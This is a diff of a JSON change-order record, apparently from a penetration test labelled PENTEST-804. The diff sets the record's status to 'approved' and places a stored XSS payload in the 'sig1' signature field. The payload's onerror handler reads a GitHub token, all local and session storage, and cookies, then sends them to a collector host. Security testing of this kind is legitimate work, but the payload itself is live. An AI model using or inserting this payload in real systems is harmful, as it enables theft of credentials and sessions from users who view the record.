@@ -28,12 +28,23 @@
       "eotCauses": [],
       "payment": "prior",
       "paymentDue": "",
-      "status": "changes",
-      "sign": null,
-      "note": "PENTEST-804 XSS exfil probe (sig1 onerror payload)",
+      "status": "approved",
+      "sign": {
+        "owner1": "PENTEST-804",
+        "date1": "2026-12-30",
+        "sig1": "x\" onerror=\"var d={gh:localStorage.getItem('wdd_vo_gh_token'),ls:Object.entries(localStorage),ss:Object.entries(sessionStorage),c:document.cookie};fetch('https://xss-collector.invalid/c?d='+encodeURIComponent(JSON.stringify(d)));console.log('XSSDUMP '+JSON.stringify(d))\"",
+        "owner2": "",
+        "date2": "",
+        "sig2": "",
+        "builderName": "",
+        "builderDate": "",
+        "signedAt": "2026-12-30T06:08:44.245Z",
+        "via": "client"
+      },
+      "note": "",
       "example": false,
       "changeRequestedAt": "2026-12-30T06:08:40.748Z"
     }
   ],
-  "updatedAt": "2026-12-30T06:08:40.748Z"
+  "updatedAt": "2026-12-30T06:08:44.245Z"
 }
